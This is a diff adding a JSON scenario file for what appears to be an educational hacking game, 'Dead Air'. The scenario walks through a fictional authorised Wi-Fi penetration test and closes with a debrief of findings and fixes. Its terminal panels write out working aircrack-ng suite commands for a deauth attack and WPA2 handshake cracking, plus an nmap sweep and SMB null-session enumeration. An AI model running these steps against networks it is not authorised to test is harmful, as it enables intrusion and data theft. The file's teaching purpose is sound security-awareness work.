@@ -1,0 +1,172 @@
+{
+  "meta": {
+    "id": "wifi_hacking",
+    "title": "Dead Air",
+    "tagline": "The weakest link in any network is the one you can't see.",
+    "genre": "Wireless Network Attack",
+    "difficulty": 2,
+    "chapters": 3,
+    "color": "#00bfff",
+    "icon": "📶",
+    "cover_bg": "#000814"
+  },
+  "chapters": [
+    {
+      "id": "ch1",
+      "title": "Chapter 1",
+      "subtitle": "Scanning the Air",
+      "scenes": [
+        {
+          "id": "start",
+          "type": "story",
+          "image": "https://images.unsplash.com/photo-1544197150-b99a580bb7a8?w=900&q=80&fit=crop",
+          "image_caption": "Coffee shop — rogue access point territory",
+          "location": "📍  City Café District  |  Wireless Pentest  |  11:00 AM",
+          "panels": [
+            { "type": "narration", "text": "A corporate client hired you to test their wireless security. Their office is in a busy co-working space — dozens of BSSIDs in range." },
+            { "type": "narration", "text": "Your toolkit: a Panda WiFi adapter in monitor mode, Kali Linux, aircrack-ng suite." },
+            { "type": "dialogue", "speaker": "YOU", "text": "Let's see what's broadcasting." }
+          ],
+          "terminal": [],
+          "choices": [
+            { "text": "Put the adapter in monitor mode and scan", "next": "monitor_scan", "score": 100 }
+          ]
+        },
+        {
+          "id": "monitor_scan",
+          "type": "hack",
+          "image": "https://images.unsplash.com/photo-1516321318423-f06f85e504b3?w=900&q=80&fit=crop",
+          "image_caption": "airodump-ng — networks in range",
+          "location": "📶  Monitor Mode  |  Channel Sweep  |  11:05 AM",
+          "panels": [
+            { "type": "narration", "text": "You put wlan0 into monitor mode. The airwaves open up around you like a city at night — signals everywhere." }
+          ],
+          "terminal": [
+            { "cmd": "airmon-ng start wlan0", "delay": 400, "output": "PHY  Interface  Driver    Chipset\nphy0  wlan0      rt2800usb  Ralink RT2870\n\n[+] Monitor mode enabled on wlan0mon" },
+            { "cmd": "airodump-ng wlan0mon", "delay": 700, "output": " BSSID              PWR  Beacons  #Data  CH  ENC   ESSID\n AA:BB:CC:11:22:33  -42     234    1820   6  WPA2  CorpNet-Internal\n DD:EE:FF:44:55:66  -61     112     220   1  WPA2  Nexagen-Guest\n 11:22:33:AA:BB:CC  -70      44      12  11  WEP   OldPrinter_3F\n 77:88:99:DD:EE:FF  -55     298    4421   6  WPA2  Nexagen-Staff\n\n[+] Target identified: Nexagen-Staff (strongest signal, staff SSID)" }
+          ],
+          "panels_after": [
+            { "type": "narration", "text": "Nexagen-Staff on channel 6. WPA2. Strongest signal. That's the target." },
+            { "type": "dialogue", "speaker": "YOU", "text": "Also — an old printer still broadcasting WEP. WEP is broken. That's a bonus finding." }
+          ],
+          "choices": [
+            { "text": "Capture the WPA2 handshake", "next": "capture_hs", "score": 150 }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "ch2",
+      "title": "Chapter 2",
+      "subtitle": "The Handshake",
+      "scenes": [
+        {
+          "id": "capture_hs",
+          "type": "hack",
+          "image": "https://images.unsplash.com/photo-1526374965328-7f61d4dc18c5?w=900&q=80&fit=crop",
+          "image_caption": "WPA2 4-way handshake captured",
+          "location": "🤝  Handshake Capture  |  Nexagen-Staff  |  11:18 AM",
+          "panels": [
+            { "type": "narration", "text": "To capture the WPA2 handshake, you need to either wait for a device to connect, or force a reconnection with a deauth attack." }
+          ],
+          "terminal": [
+            { "cmd": "airodump-ng -c 6 --bssid 77:88:99:DD:EE:FF -w capture wlan0mon", "delay": 500, "output": "[Capturing on channel 6...] BSSID: 77:88:99:DD:EE:FF\nConnected stations: 3 devices\nWaiting for handshake..." },
+            { "cmd": "aireplay-ng -0 3 -a 77:88:99:DD:EE:FF wlan0mon", "delay": 600, "output": "11:19:03  Sending DeAuth to broadcast\n11:19:03  Sending DeAuth (BSSID: 77:88:99:DD:EE:FF)\n11:19:04  Sending DeAuth (BSSID: 77:88:99:DD:EE:FF)" },
+            { "cmd": "# Handshake captured", "delay": 300, "output": "WPA handshake: 77:88:99:DD:EE:FF\n[+] Saved to capture-01.cap\n[!] 3 clients deauthenticated and forced to reconnect" }
+          ],
+          "panels_after": [
+            { "type": "narration", "text": "Handshake captured. Three employees briefly lost WiFi. They reconnected within seconds, never noticing." }
+          ],
+          "choices": [
+            { "text": "Crack the WPA2 password with aircrack-ng", "next": "crack", "score": 200 }
+          ]
+        },
+        {
+          "id": "crack",
+          "type": "hack",
+          "image": "https://images.unsplash.com/photo-1591370874773-6702e8f12fd8?w=900&q=80&fit=crop",
+          "image_caption": "aircrack-ng — WPA2 key cracked",
+          "location": "🔓  Password Cracking  |  aircrack-ng  |  11:25 AM",
+          "panels": [
+            { "type": "narration", "text": "You feed the handshake file into aircrack-ng with the rockyou wordlist. IT departments often set memorable WiFi passwords." }
+          ],
+          "terminal": [
+            { "cmd": "aircrack-ng -w /usr/share/wordlists/rockyou.txt capture-01.cap", "delay": 1200, "output": "Opening capture-01.cap\nRead 12847 packets.\n\n   #  BSSID              ESSID          Encryption\n   1  77:88:99:DD:EE:FF  Nexagen-Staff  WPA (1 handshake)\n\nChoosing first network as target.\n\n[00:00:47] 122816/9822769 keys tested (2614.23 k/s)\n\n                   KEY FOUND! [ nexagen2024 ]\n\nMaster Key: A1 B2 C3 D4 E5 F6 G7 H8" }
+          ],
+          "panels_after": [
+            { "type": "narration", "text": "nexagen2024. 47 seconds. They used the company name and the year. Classic." },
+            { "type": "dialogue", "speaker": "YOU", "text": "Now I'm on their internal WiFi. Whatever's on this network is now mine to see." }
+          ],
+          "choices": [
+            { "text": "Connect and map the internal network", "next": "network_map", "score": 300 }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "ch3",
+      "title": "Chapter 3",
+      "subtitle": "Inside the Wire",
+      "scenes": [
+        {
+          "id": "network_map",
+          "type": "hack",
+          "image": "https://images.unsplash.com/photo-1558494949-ef010cbdcc31?w=900&q=80&fit=crop",
+          "image_caption": "Internal network mapped — shared drives visible",
+          "location": "🔍  Internal Network  |  192.168.1.0/24  |  11:31 AM",
+          "panels": [
+            { "type": "narration", "text": "You connect to Nexagen-Staff. DHCP assigns you an IP in the 192.168.1.0/24 range. You're inside." }
+          ],
+          "terminal": [
+            { "cmd": "nmap -sn 192.168.1.0/24", "delay": 800, "output": "192.168.1.1   — Router/Gateway\n192.168.1.10  — NAS-Storage (Synology)\n192.168.1.11  — FileServer-Win2019\n192.168.1.20  — Printer-3rd-Floor\n192.168.1.50  — Dev-Workstation\n192.168.1.100 — CorpWebApp (internal only)" },
+            { "cmd": "smbclient -L //192.168.1.11 -N", "delay": 500, "output": "Sharename    Type    Comment\n---------    ----    -------\nFinance      Disk    Finance Dept Files\nHR           Disk    Human Resources\nShared       Disk    General Shared\n\n[!] No authentication required — NULL session allowed" }
+          ],
+          "panels_after": [
+            { "type": "narration", "text": "The file server allows null sessions. Finance files, HR records — all accessible to anyone on the WiFi network." },
+            { "type": "narration", "text": "Anyone who guesses the WiFi password from a parking lot owns this company's data." }
+          ],
+          "choices": [
+            { "text": "[ MISSION COMPLETE — VIEW DEBRIEF ]", "next": "__end__", "score": 500 }
+          ]
+        }
+      ]
+    }
+  ],
+  "debrief": {
+    "title": "📶  DEAD AIR — COMPLETE",
+    "sections": [
+      {
+        "label": "VULNERABILITIES FOUND",
+        "color": "#ff0040",
+        "items": [
+          "WPA2 password was company name + year — cracked in 47 seconds",
+          "Deauth attack forced reconnections silently",
+          "File server allowed null SMB sessions (no auth)",
+          "Legacy printer still using WEP encryption (completely broken)",
+          "No VLAN separation between staff WiFi and file servers"
+        ]
+      },
+      {
+        "label": "REAL WORLD IMPACT",
+        "color": "#00bfff",
+        "items": [
+          "Attacker needs only a laptop and $15 WiFi adapter from a car park",
+          "WPA2 dictionary attacks are trivial with GPUs",
+          "Evil twin attacks can intercept HTTPS via SSLstrip",
+          "Karma attacks auto-connect client devices to rogue APs"
+        ]
+      },
+      {
+        "label": "FIXES",
+        "color": "#00ff41",
+        "items": [
+          "WPA3 Enterprise with certificate-based authentication (802.1X)",
+          "Strong random WiFi passwords — minimum 20 chars, no words",
+          "VLAN isolation: separate guest, staff, IoT networks",
+          "Replace all WEP devices immediately",
+          "Enable SMB signing and require authentication on all shares"
+        ]
+      }
+    ]
+  }
+}
